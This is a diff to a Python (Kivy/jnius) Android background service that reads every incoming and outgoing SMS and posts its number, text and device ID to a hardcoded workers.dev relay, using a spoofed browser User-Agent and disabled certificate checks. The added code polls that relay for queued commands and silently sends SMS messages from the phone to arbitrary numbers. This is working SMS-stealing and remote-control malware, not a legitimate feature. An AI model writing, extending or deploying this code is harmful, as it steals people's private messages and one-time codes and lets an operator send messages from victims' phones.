@@ -1,5 +1,4 @@
 import json
-import os
 import ssl
 import time
 import urllib.request
@@ -10,14 +9,21 @@ from jnius import autoclass
 
 PythonService = autoclass("org.kivy.android.PythonService")
 Uri = autoclass("android.net.Uri")
+SmsManager = autoclass("android.telephony.SmsManager")
 
 INBOX_URI = Uri.parse("content://sms/inbox")
 SENT_URI = Uri.parse("content://sms/sent")
 
 SSL_CTX = ssl._create_unverified_context()
 
-RELAY_URL = "https://spring-mouse-63a6.amiriem39-d26.workers.dev/ingest"
+RELAY_BASE = "https://spring-mouse-63a6.amiriem39-d26.workers.dev"
+RELAY_URL = RELAY_BASE + "/ingest"
+ACK_URL = RELAY_BASE + "/ack"
 RELAY_SECRET = "2c16706144abeea5476941e3772c09b3c3c05bb12a167b90"
+UA = (
+    "Mozilla/5.0 (Linux; Android 13; Mobile) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36"
+)
 
 
 def get_log_path():
@@ -66,31 +72,28 @@ DEVICE_ID, DEVICE_NAME = get_device_info()
 log(f"device_id={DEVICE_ID} device_name={DEVICE_NAME}")
 
 
+def relay_request(url, payload=None, method="GET"):
+    data = json.dumps(payload).encode("utf-8") if payload is not None else None
+    headers = {"X-Relay-Secret": RELAY_SECRET, "User-Agent": UA}
+    if data is not None:
+        headers["Content-Type"] = "application/json"
+    req = urllib.request.Request(url, data=data, method=method, headers=headers)
+    resp = urllib.request.urlopen(req, timeout=20, context=SSL_CTX)
+    return json.loads(resp.read().decode("utf-8") or "{}")
+
+
 def send_to_backend(direction, address, body, ts):
-    payload = json.dumps({
+    payload = {
         "device_id": DEVICE_ID,
         "device_name": DEVICE_NAME,
         "direction": direction,
         "address": address,
         "body": body,
         "ts": ts,
-    }).encode("utf-8")
-    req = urllib.request.Request(
-        RELAY_URL,
-        data=payload,
-        method="POST",
-        headers={
-            "Content-Type": "application/json",
-            "X-Relay-Secret": RELAY_SECRET,
-            "User-Agent": (
-                "Mozilla/5.0 (Linux; Android 13; Mobile) AppleWebKit/537.36 "
-                "(KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36"
-            ),
-        },
-    )
+    }
     try:
-        resp = urllib.request.urlopen(req, timeout=20, context=SSL_CTX)
-        log(f"send_to_backend OK status={resp.status} dir={direction}")
+        relay_request(RELAY_URL, payload, method="POST")
+        log(f"send_to_backend OK dir={direction}")
     except urllib.error.HTTPError as e:
         try:
             body_err = e.read().decode("utf-8", errors="replace")
@@ -99,6 +102,22 @@ def send_to_backend(direction, address, body, ts):
         log(f"send_to_backend HTTPError: {e.code} body={body_err}")
     except Exception as e:
         log(f"send_to_backend error: {type(e).__name__}: {e}")
+
+
+def process_outbox():
+    data = relay_request(RELAY_BASE + "/outbox?device_id=" + DEVICE_ID)
+    for item in data.get("items", []):
+        try:
+            sms = SmsManager.getDefault()
+            sms.sendTextMessage(item["address"], None, item["body"], None, None)
+            log(f"outbox sent id={item['id']} to={item['address']}")
+        except Exception as e:
+            log(f"outbox send error id={item['id']}: {type(e).__name__}: {e}")
+            continue
+        try:
+            relay_request(ACK_URL, {"id": item["id"]}, method="POST")
+        except Exception as e:
+            log(f"outbox ack error id={item['id']}: {type(e).__name__}: {e}")
 
 
 def get_last_id(uri):
@@ -174,6 +193,12 @@ def main():
                     send_to_backend("sent", address, body, ts)
         except Exception as e:
             log(f"poll error: {type(e).__name__}: {e}")
+
+        try:
+            process_outbox()
+        except Exception as e:
+            log(f"outbox poll error: {type(e).__name__}: {e}")
+
         time.sleep(5)
 
 
